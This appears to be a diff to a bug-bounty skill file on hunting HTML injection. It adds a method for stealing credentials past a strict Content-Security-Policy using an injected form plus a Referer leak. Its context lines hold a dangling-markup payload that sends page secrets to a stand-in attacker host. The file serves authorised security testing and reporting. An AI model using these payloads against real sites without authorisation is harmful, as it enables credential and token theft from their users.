@@ -2,7 +2,7 @@
 name: hunt-html-injection
 description: "Hunt HTML Injection — user-supplied input is rendered as raw HTML in the response without sanitisation, allowing an attacker to inject arbitrary HTML tags (but not necessarily JavaScript). Lower severity than XSS but enables phishing, UI manipulation, and credential harvesting via injected forms. Use when testing text-display surfaces (search results, profile fields, comments, error messages, feedback forms). For markup that executes JavaScript, escalate to hunt-xss."
 sources: hackerone_public, public_research
-report_count: 6
+report_count: 7
 ---
 
 ## What is HTML Injection
@@ -19,6 +19,7 @@ HTML Injection occurs when user input is inserted into a page's HTML without esc
 - Stepping stone to XSS (may be blocked by WAF on `<script>` but not `<img onerror>`)
 - **Dangling-markup exfiltration** — even with `<script>` and event handlers filtered, an *unterminated* tag can capture page content that follows it. Inject `<img src='//attacker.tld/log?html=` (no closing quote/`>`); the browser treats everything up to the next `'` as the URL, leaking any CSRF token, secret, or PII rendered after your injection point to your server. Works where full XSS is blocked but raw `<` is reflected.
 - **Email/notification-context injection** — a field reflected unescaped into a transactional email (signup confirmation, admin alert, support-chat transcript) renders injected `<a>`/`<img>`/dangling markup in the *recipient's* inbox — an audience the web UI can't reach, and often the only place HTML is rendered unfiltered. Inject into name/subject/comment, then read the raw email source. Disclosed class: <https://hackerone.com/reports/1935628>, <https://hackerone.com/reports/3556892>.
+- **Form-based credential theft that survives a strict CSP** — don't dismiss an HTML-injection sink just because the response ships `Content-Security-Policy: default-src 'none'`. CSP's `form-action` directive does **not** inherit from `default-src`; if it's absent, or set to `'self'`, a bare injected `<form>` with no `action` attribute still submits (via GET) back to the current URL, which the policy allows, with no script involved at all. Check the policy first, then: (1) inject a credential-harvesting form (username/password inputs, no `action`) into the sink — on submit the values land in the query string of a same-site request; (2) if you also control a *second* reflected parameter, pair it with a hidden field so the submission re-triggers your injection on the next response, letting you chain a `<meta http-equiv="refresh">`/referrer-leak to push that query string (now containing the credentials) to an attacker-controlled origin via the `Referer` header. Report the missing/weak `form-action` directive even standalone — it's the root cause. Source: Gareth Heyes (PortSwigger Research), "Blind trust: stealing credentials through CSP" (Nov 2026), <https://portswigger.net/research/blind-trust-stealing-credentials-through-csp>.
 
 ## Attack Surface
 
@@ -49,6 +50,8 @@ Use a unique string as CANARY (something distinct to this test run). **Proof:** 
 **For stored injection:** inject into the storage endpoint, then GET the page where the value is displayed and check for unescaped tags.
 
 **Escalate immediately:** if `<b>` injection works, try `<script>alert(1)</script>` — the same unsanitised input may allow full XSS.
+
+**When CSP blocks script entirely, don't give up on the sink** — pull `Content-Security-Policy` and check `form-action` specifically (it's not covered by `default-src`). If it's missing or `'self'`, inject a login-style `<form>` (no `action`) instead of a script tag; a successful submission redirecting the browser back to the current URL with your injected field names in the query string proves the bypass even with `default-src 'none'`.
 
 ## Proof
 
